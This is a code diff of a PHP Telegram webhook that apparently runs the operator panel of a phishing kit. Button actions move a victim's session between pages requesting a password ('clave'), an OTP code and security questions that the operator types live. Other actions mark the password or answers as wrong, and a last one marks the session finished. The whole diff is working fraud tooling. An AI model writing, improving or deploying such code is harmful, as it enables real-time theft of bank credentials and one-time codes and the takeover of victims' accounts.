@@ -13,7 +13,7 @@ if (!is_array($update)) {
 
 $sesiones = cargarSesiones();
 
-// 1) Pulsación de botones en Telegram
+// 1) Botones en Telegram
 if (isset($update['callback_query']) && is_array($update['callback_query'])) {
     $cq = $update['callback_query'];
     $cbId = (string)($cq['id'] ?? '');
@@ -45,23 +45,30 @@ if (isset($update['callback_query']) && is_array($update['callback_query'])) {
         $s['chat_id'] = $chatIdActual;
     }
 
-    $respuestaBot = 'Acción aplicada';
+    $respuestaBot = 'Acción enviada con éxito';
 
     switch ($accion) {
         case 'preguntas':
             $s['esperando_preguntas_paso'] = 1;
+            $s['pregunta_1'] = '-';
+            $s['pregunta_2'] = '-';
             $s['destino'] = 'carga';
             $s['error'] = false;
-            $s['estado'] = '❓ Responde (Reply) con la Pregunta 1';
-            $respuestaBot = 'Responde al mensaje con Pregunta 1';
+            $s['estado'] = '✍️ Esperando Pregunta 1';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            enviarPromptPreguntaTelegram($sid, $s, 1);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         case 'preguntas_err':
             $s['esperando_preguntas_paso'] = null;
             $s['destino'] = 'preguntas_err';
             $s['error'] = true;
-            $s['estado'] = '⚠️ Respuestas erradas';
-            $respuestaBot = 'Marcado preguntas erradas';
+            $s['estado'] = '⚠️ Preguntas erradas';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         case 'clave':
@@ -69,7 +76,9 @@ if (isset($update['callback_query']) && is_array($update['callback_query'])) {
             $s['destino'] = 'clave';
             $s['error'] = false;
             $s['estado'] = '🔑 Solicitando clave';
-            $respuestaBot = 'Enviando a página de clave';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         case 'clave_err':
@@ -77,7 +86,9 @@ if (isset($update['callback_query']) && is_array($update['callback_query'])) {
             $s['destino'] = 'clave_err';
             $s['error'] = true;
             $s['estado'] = '❌ Clave errónea';
-            $respuestaBot = 'Marcado clave errónea';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         case 'otp':
@@ -85,7 +96,9 @@ if (isset($update['callback_query']) && is_array($update['callback_query'])) {
             $s['destino'] = 'otp';
             $s['error'] = false;
             $s['estado'] = '📲 Solicitando OTP';
-            $respuestaBot = 'Enviando a página OTP';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         case 'ok':
@@ -93,23 +106,23 @@ if (isset($update['callback_query']) && is_array($update['callback_query'])) {
             $s['destino'] = 'finalizado';
             $s['error'] = false;
             $s['estado'] = '✅ Finalizado / OK';
-            $respuestaBot = 'Marcado como finalizado';
+            $s['ultimo_cambio'] = time();
+            actualizarTarjetaTelegram($sid, $s, false);
+            $respuestaBot = 'Acción enviada con éxito';
             break;
 
         default:
-            $respuestaBot = 'Acción no reconocida';
+            $respuestaBot = 'Acción enviada con éxito';
             break;
     }
 
-    $s['ultimo_cambio'] = time();
-    actualizarTarjetaTelegram($sid, $s, false);
     guardarSesiones($sesiones);
     responderCallbackTelegram($cbId, $respuestaBot, false);
     echo json_encode(['ok' => true]);
     exit;
 }
 
-// 2) Respuesta (Reply) del operador en Telegram para escribir Pregunta 1 y Pregunta 2
+// 2) Respuesta (Reply) del operador para Pregunta 1 y luego Pregunta 2
 if (isset($update['message']) && is_array($update['message'])) {
     $msg = $update['message'];
     $texto = trim((string)($msg['text'] ?? ''));
@@ -121,38 +134,44 @@ if (isset($update['message']) && is_array($update['message'])) {
             if (!is_array($sItem)) {
                 continue;
             }
-            if ((int)($sItem['message_id'] ?? 0) === $replyToId) {
-                $sItem['chat_id'] = $chatIdMsg;
 
-                // Soporta "Pregunta 1 | Pregunta 2" en un solo reply o paso 1 y paso 2 por separado
-                if (strpos($texto, '|') !== false) {
-                    $partesQ = explode('|', $texto, 2);
-                    $sItem['pregunta_1'] = trim($partesQ[0]);
-                    $sItem['pregunta_2'] = trim($partesQ[1]);
+            $esMensajeSesion = ((int)($sItem['message_id'] ?? 0) === $replyToId);
+            $esMensajePrompt = ((int)($sItem['prompt_msg_id'] ?? 0) === $replyToId);
+
+            if ($esMensajeSesion || $esMensajePrompt) {
+                $sItem['chat_id'] = $chatIdMsg;
+                $pasoActual = (int)($sItem['esperando_preguntas_paso'] ?? 0);
+
+                if ($pasoActual === 2) {
+                    $sItem['pregunta_2'] = $texto;
                     $sItem['esperando_preguntas_paso'] = null;
                     $sItem['destino'] = 'preguntas';
                     $sItem['error'] = false;
-                    $sItem['estado'] = '❓ 2 preguntas enviadas al usuario';
-                } else {
-                    $pasoActual = (int)($sItem['esperando_preguntas_paso'] ?? 0);
-                    if ($pasoActual === 2 || (!empty($sItem['pregunta_1']) && empty($sItem['pregunta_2']))) {
-                        $sItem['pregunta_2'] = $texto;
-                        $sItem['esperando_preguntas_paso'] = null;
-                        $sItem['destino'] = 'preguntas';
-                        $sItem['error'] = false;
-                        $sItem['estado'] = '❓ 2 preguntas enviadas al usuario';
-                    } else {
-                        $sItem['pregunta_1'] = $texto;
-                        $sItem['pregunta_2'] = '-';
-                        $sItem['esperando_preguntas_paso'] = 2;
-                        $sItem['destino'] = 'carga';
-                        $sItem['error'] = false;
-                        $sItem['estado'] = '✍️ Pregunta 1 lista — Responde (Reply) con Pregunta 2';
+                    $sItem['estado'] = '❓ 2 preguntas enviadas';
+                    $sItem['ultimo_cambio'] = time();
+
+                    if (!empty($sItem['prompt_msg_id'])) {
+                        telegramRequest('deleteMessage', [
+                            'chat_id' => $chatIdMsg,
+                            'message_id' => (int)$sItem['prompt_msg_id'],
+                        ]);
+                        $sItem['prompt_msg_id'] = null;
                     }
+
+                    actualizarTarjetaTelegram($sidKey, $sItem, false);
+                } else {
+                    $sItem['pregunta_1'] = $texto;
+                    $sItem['pregunta_2'] = '-';
+                    $sItem['esperando_preguntas_paso'] = 2;
+                    $sItem['destino'] = 'carga';
+                    $sItem['error'] = false;
+                    $sItem['estado'] = '✍️ Pregunta 1 guardada — Esperando Pregunta 2';
+                    $sItem['ultimo_cambio'] = time();
+
+                    actualizarTarjetaTelegram($sidKey, $sItem, false);
+                    enviarPromptPreguntaTelegram($sidKey, $sItem, 2);
                 }
 
-                $sItem['ultimo_cambio'] = time();
-                actualizarTarjetaTelegram($sidKey, $sItem, false);
                 guardarSesiones($sesiones);
                 break;
             }
